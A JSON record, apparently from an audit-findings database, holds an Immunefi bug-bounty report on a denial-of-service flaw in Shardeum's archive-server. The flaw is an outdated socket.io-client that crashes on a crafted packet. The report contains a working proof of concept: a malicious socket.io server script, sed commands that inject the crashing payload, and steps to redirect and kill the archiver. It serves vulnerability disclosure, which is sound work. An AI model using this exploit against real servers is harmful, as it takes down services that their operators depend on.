@@ -1,0 +1,49 @@
+{
+  "error": "Missing final languages after categorization",
+  "finding": {
+    "auditfirm_id": "26",
+    "auditfirms_auditfirm": {
+      "logo_square": "immunefi_square.png",
+      "name": "Immunefi"
+    },
+    "bookmarked": false,
+    "content": "\n## archive-server can be killed by connected shardus-instance\n\n\n\nReport type: Websites and Applications\n\n\nTarget: https://github.com/shardeum/archive-server/tree/dev\n\nImpacts:\n\n* Taking down the application/website\n\n### Description\n\n### Brief/Intro\n\nOn boot the `archive-server` connects to a randomized `shardus-instance`. This instance has the power to kill the process that runs the archive server.\n\n### Vulnerability Details\n\nArchive-server is using an outdated socket.io-client. The old implementation has issues with specially crafted packets.\n\nSince Archive-server does not do any special error handling the error in the socket.io-client can bubble up \"uncatched\" and kill the process.\n\nSince the archive-server tries to randomly connect to a shardus-instance, it might not be a terrifying issue. Otoh I saw references in the documentation that archive servers should be rewarded for their service in the future, so there would be incentive to try to kill archive servers that you don't run ...\n\n### Proof of concept\n\n## Prepare\n\n```\napt-get update\napt-get -y install git-core curl build-essential python3 vim\ncurl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.39.7/install.sh | bash\nexport NVM_DIR=\"$HOME/.nvm\"\n[ -s \"$NVM_DIR/nvm.sh\" ] && \\. \"$NVM_DIR/nvm.sh\"  # This loads nvm\n[ -s \"$NVM_DIR/bash_completion\" ] && \\. \"$NVM_DIR/bash_completion\"  # This loads nvm bash_completion\ncurl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh\nsource \"$HOME/.cargo/env\"\nrustup install 1.74.1; rustup default 1.74.1\nnvm install 18.16.1; nvm use 18.16.1\nnpm i -g node-gyp\n```\n\n## create and start evil shardus-instance\n\nIn one terminal\n\n### Create folder\n\n```\nmkdir /tmp/net_attack\ncd /tmp/net_attack\n```\n\n### save as package.json\n\n```\n{\n  \"dependencies\": {\n    \"engine.io-client\": \"~3.5.0\",\n    \"express\": \"^4.19.2\",\n    \"socket.io\": \"^2.5.1\",\n    \"socket.io-client\": \"^2.5.0\"\n  }\n}\n```\n\n### save as evil-shardus.js\n\n```\nconst PORT = 3030;\nconst app = require('express')();\nconst http = require('http').createServer(app);\nconst io = require('socket.io')(http, {cors: {origin: \"*\",methods: [\"GET\", \"POST\"]}});\n\nio.on('connection', (socket) => {\n        console.log('A user connected', new Date());\n\n        socket.on('ARCHIVER_PUBLIC_KEY', (key) => {\n                console.log('ARCHIVER WITH KEY CONNECTED', key);\n        });\n\n        setTimeout(() => {\n                console.log('killing archiver', new Date());\n                socket.emit('doesnt', 'matter'); // this will be overriden by our encoder implementation\n        }, 60_000);\n});\n\nhttp.listen(PORT, () => {\n  console.log(`Server running on port ${PORT}`);\n});\n```\n\n### install packages and replace encoder with evil encoder\n\n```\nnpm install\nsed -i 's/var encoding = encodeAsString(obj);/var encoding = encodeAsString(obj); if (obj.type == 2) encoding = '\"'\"'2[{\"toString\":\"rip\"}]'\"'\"';/' ./node_modules/socket.io-client/node_modules/socket.io-parser/index.js\nsed -i 's/var encoding = encodeAsString(obj);/var encoding = encodeAsString(obj); if (obj.type == 2) encoding = '\"'\"'2[{\"toString\":\"rip\"}]'\"'\"';/' ./node_modules/socket.io-parser/index.js\n```\n\n#### run evil shardus instance\n\n```\nnode evil-shardus.js\n```\n\n## run archiver\n\nI could not find another script that made this easy. So just reusing the stuff I had for the other bugs ...\n\nWe will reuse the shardeum repo and the `shardus start 10` to run an archiver. But before we run the archiver, we make sure it connects to the evil -shardus.js.\n\nIn another terminal\n\n### general setup\n\n```\ncd tmp\ngit clone https://github.com/shardeum/shardeum.git; cd shardeum; git switch dev\nnpm ci\nnpm install -g shardus\nnpm update @shardus/archiver\ngit apply debug-10-nodes.patch\nnpm run prepare\n```\n\n### make sure that archiver connects to our evil implementation of a shardus-instance\n\n```\nsed -i 's/const socketClient = ioclient.connect(`http:\\/\\/${node\\.ip}:${node\\.port}`);/const socketClient = ioclient.connect(`http:\\/\\/${node\\.ip}:3030`);/' ./node_modules/@shardus/archiver/build/Data/Data.js\n```\n\n### run shardus\n\nWe run shardus, and observe our archive server disappear when the evil-shardus terminal prints \"killing archiver\". (60 second wait in current evil-shardus.js)\n\n```\nshardus start 10; \nPID=$(ps -ef | grep \"archiver/build/server.js\" | tr -s \" \" | cut -f2 -d\" \" | head -n1); \nwatch -n2 \"ps -ef | grep \"$PID\" | grep -v watch | grep node\"\n```\n",
+    "contest_id": "",
+    "contest_link": "https://github.com/immunefi-team/Past-Audit-Competitions/blob/main/Shardeum%20Ancillaries/Boost%20_%20Shardeum_%20Ancillaries%2034298%20-%20%5BWebsites%20and%20Applications%20-%20Medium%5D%20archive-server%20can%20be%20killed%20by%20connected%20shardus-instance.md",
+    "contest_prize_txt": "",
+    "finders_count": 1,
+    "firm_logo_square": "immunefi_square.png",
+    "firm_name": "Immunefi",
+    "general_score": 0,
+    "github_link": "https://github.com/immunefi-team/Past-Audit-Competitions/blob/main/Shardeum%20Ancillaries/Boost%20_%20Shardeum_%20Ancillaries%2034298%20-%20%5BWebsites%20and%20Applications%20-%20Medium%5D%20archive-server%20can%20be%20killed%20by%20connected%20shardus-instance.md",
+    "id": "61096",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "riproprip"
+        }
+      }
+    ],
+    "issues_issuetagscore": [],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "3293",
+    "protocol_name": "Shardeum: Ancillaries",
+    "protocols_protocol": {
+      "name": "Shardeum: Ancillaries",
+      "protocols_protocolcategoryscore": []
+    },
+    "quality_score": 0,
+    "read": false,
+    "report_date": {},
+    "slug": "archive-server-can-be-killed-by-connected-shardus-instance-immunefi-shardeum-ancillaries-git",
+    "source_link": "https://github.com/immunefi-team/Past-Audit-Competitions/blob/main/Shardeum%20Ancillaries/Boost%20_%20Shardeum_%20Ancillaries%2034298%20-%20%5BWebsites%20and%20Applications%20-%20Medium%5D%20archive-server%20can%20be%20killed%20by%20connected%20shardus-instance.md",
+    "sponsor_link": "https://immunefi.com/bounty/shardeum-ancillaries-boost/",
+    "sponsor_name": "",
+    "summary": "\nThe report discusses a vulnerability in the archive-server application that can cause it to crash. The vulnerability is caused by an outdated socket.io-client implementation, which can be exploited by a specially crafted packet. This can lead to the process running the archive server to be killed. To demonstrate this, the report provides a proof of concept by creating an \"evil\" shardus-instance that can connect to the archive server and send a malicious packet to trigger the vulnerability. This can potentially be used to take down the archive server and disrupt its service. The report suggests updating the socket.io-client to address this vulnerability.",
+    "title": "archive-server can be killed by connected shardus-instance"
+  },
+  "generated_at": "2026-02-27T19:39:21.502871+00:00"
+}
